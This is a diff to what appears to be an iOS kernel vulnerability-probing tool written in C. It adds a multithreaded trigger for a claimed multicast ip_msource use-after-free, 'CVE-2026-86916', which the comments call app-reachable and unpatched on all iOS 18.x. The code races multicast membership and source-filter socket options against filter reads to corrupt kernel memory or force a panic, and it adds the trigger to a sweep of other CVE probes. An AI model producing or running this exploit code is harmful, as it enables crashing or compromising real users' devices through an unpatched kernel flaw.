@@ -3338,6 +3338,133 @@ static void ipctab_probe(void)
     log_line("[i] ipctab: done\n");
 }
 
+// ===== CVE-2026-86916: IGMP/multicast ip_msource UAF =====
+// Kernel UAF fixed ONLY in iOS 26.7/27 + macOS - never backported to
+// 18.x, so live on 18.7.8. ip_msource RB-tree nodes (kalloc.48) freed
+// while membership/filter state still references them; getsourcefilter /
+// IP_MSFILTER walks read stale nodes, drop/leave races give UAF write
+// via RB rotation. App-reachable via plain multicast setsockopts.
+// Research: HiItsMe2117 ios26-kernel-research. May panic.
+#define IGMAP_NSOCK 24
+#define IGMAP_NSRC 32
+static volatile int igmp_stop;
+static volatile unsigned long igmp_ops, igmp_reads;
+
+typedef struct {
+    int fd;
+    struct in_addr grp;
+    struct in_addr srcs[IGMAP_NSRC];
+} igmp_ctx_t;
+
+static void igmp_churn(void *arg)
+{
+    igmp_ctx_t *cx = (igmp_ctx_t *)arg;
+    struct ip_mreq m;
+    struct ip_mreq_source ms;
+    int i = 0;
+    while (!igmp_stop) {
+        i++;
+        // join/leave group
+        m.imr_multiaddr = cx->grp;
+        m.imr_interface.s_addr = htonl(INADDR_ANY);
+        setsockopt(cx->fd, IPPROTO_IP, IP_ADD_MEMBERSHIP, &m, sizeof(m));
+        igmp_ops++;
+        // add/drop source filters round-robin
+        ms.imr_multiaddr = cx->grp;
+        ms.imr_interface.s_addr = htonl(INADDR_ANY);
+        ms.imr_sourceaddr = cx->srcs[i % IGMAP_NSRC];
+        setsockopt(cx->fd, IPPROTO_IP, IP_ADD_SOURCE_MEMBERSHIP,
+                   &ms, sizeof(ms));
+        igmp_ops++;
+        ms.imr_sourceaddr = cx->srcs[(i + 7) % IGMAP_NSRC];
+        setsockopt(cx->fd, IPPROTO_IP, IP_DROP_SOURCE_MEMBERSHIP,
+                   &ms, sizeof(ms));
+        igmp_ops++;
+        // read the source-filter tree (UAF read path)
+        uint8_t rbuf[2048];
+        socklen_t rl = sizeof(rbuf);
+        memset(rbuf, 0, sizeof(rbuf));
+        struct group_filter gf;
+        gf.gf_interface = 0;
+        gf.gf_group = (struct sockaddr_storage){0};
+        gf.gf_group.ss_family = AF_INET;
+        memcpy(&((struct sockaddr_in *)&gf.gf_group)->sin_addr,
+               &cx->grp, 4);
+        gf.gf_fmode = MCAST_INCLUDE;
+        gf.gf_numsrc = 0;
+        getsockopt(cx->fd, IPPROTO_IP, MCAST_MSFILTER, &gf, &rl);
+        igmp_reads++;
+        // periodic leave
+        if ((i & 7) == 0)
+            setsockopt(cx->fd, IPPROTO_IP, IP_DROP_MEMBERSHIP,
+                       &m, sizeof(m));
+        sched_yield();
+    }
+}
+
+static void *igmp_reader(void *arg)
+{
+    igmp_ctx_t *cx = (igmp_ctx_t *)arg;
+    // getsourcefilter-style bulk read via IP_MSFILTER with big slist
+    while (!igmp_stop) {
+        struct group_filter gf;
+        memset(&gf, 0, sizeof(gf));
+        gf.gf_interface = 1; /* lo0-ish; kernel tolerates */
+        gf.gf_group.ss_family = AF_INET;
+        memcpy(&((struct sockaddr_in *)&gf.gf_group)->sin_addr,
+               &cx->grp, 4);
+        gf.gf_fmode = MCAST_INCLUDE;
+        gf.gf_numsrc = IGMAP_NSRC;
+        socklen_t rl = sizeof(gf) + IGMAP_NSRC * sizeof(struct sockaddr_storage);
+        uint8_t *buf = calloc(1, rl);
+        memcpy(buf, &gf, sizeof(gf));
+        getsockopt(cx->fd, IPPROTO_IP, MCAST_MSFILTER, buf, &rl);
+        free(buf);
+        igmp_reads++;
+        usleep(2000);
+    }
+    return NULL;
+}
+
+static void igmp_uaf_probe(void)
+{
+    log_line("[i] igmp: CVE-2026-86916 multicast UAF start\n");
+    igmp_ctx_t ctxs[IGMAP_NSOCK];
+    memset(ctxs, 0, sizeof(ctxs));
+    int n = 0;
+    for (int i = 0; i < IGMAP_NSOCK; i++) {
+        int fd = socket(AF_INET, SOCK_DGRAM, 0);
+        if (fd < 0) break;
+        ctxs[i].fd = fd;
+        ctxs[i].grp.s_addr = htonl(0xE0000001u + i); /* 224.0.0.x */
+        for (int j = 0; j < IGMAP_NSRC; j++)
+            ctxs[i].srcs[j].s_addr = htonl(0x0A000001u + j);
+        n++;
+    }
+    if (!n) { sum_line("igmp: no sockets"); return; }
+
+    igmp_stop = 0;
+    igmp_ops = igmp_reads = 0;
+    pthread_t th[IGMAP_NSOCK + 8];
+    int nth = 0;
+    for (int i = 0; i < n; i++)
+        pthread_create(&th[nth++], NULL, igmp_churn, &ctxs[i]);
+    for (int i = 0; i < n && i < 8; i++)
+        pthread_create(&th[nth++], NULL, igmp_reader, &ctxs[i]);
+
+    for (int t = 0; t < 6 && !igmp_stop; t++) {
+        sleep(5);
+        sum_line("igmp: t=%ds ops=%lu reads=%lu",
+                 (t + 1) * 5, igmp_ops, igmp_reads);
+    }
+    igmp_stop = 1;
+    for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
+    for (int i = 0; i < n; i++) close(ctxs[i].fd);
+    sum_line("igmp: done ops=%lu reads=%lu - PANIC=hit",
+             igmp_ops, igmp_reads);
+    log_line("[i] igmp: done\n");
+}
+
 // ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
 // Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
 // The real trigger needs a crafted mbuf/pkt; first find what selectors
@@ -5525,6 +5652,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
         SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
         SWEEP_PHASE(ipctab_probe);      // ipc port-request table OOB race (27.2 fix wave) - may panic
+        SWEEP_PHASE(igmp_uaf_probe);    // 86916 multicast ip_msource UAF (live on ALL 18.x) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
